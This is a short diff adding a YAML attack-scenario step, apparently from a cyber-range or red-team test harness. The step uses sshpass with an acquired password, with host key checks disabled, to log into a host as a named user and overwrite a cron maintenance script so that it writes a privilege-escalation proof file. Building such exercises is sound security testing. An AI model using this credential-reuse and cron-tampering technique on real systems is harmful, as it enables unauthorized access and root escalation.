@@ -1,0 +1,27 @@
+sessions: []
+procedure:
+- step_id: replace_cron_script
+  session: null
+  action:
+    type: exec_attacker
+    command: 'timeout 20 sshpass -p ''${acquired_password}'' ssh -o StrictHostKeyChecking=no
+      -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 -o PreferredAuthentications=password
+      -o PubkeyAuthentication=no -o NumberOfPasswordPrompts=1 -p 22 -l callie office
+      ''cat > /usr/local/bin/goe-maintenance.sh <<''"''"''GOE_CRON_SCRIPT''"''"''
+
+      #!/bin/sh
+
+      umask 022
+
+      printf ''"''"''%s\n%s\n''"''"'' ''"''"''${actor_nonce}''"''"'' "$(id -u)" >
+      /var/lib/goe-root-proof/proof.tmp
+
+      mv /var/lib/goe-root-proof/proof.tmp /var/lib/goe-root-proof/proof
+
+      GOE_CRON_SCRIPT'''
+  expect:
+    all:
+    - exit_code: 0
+  outputs:
+    write: stdout
+  timeout: 10
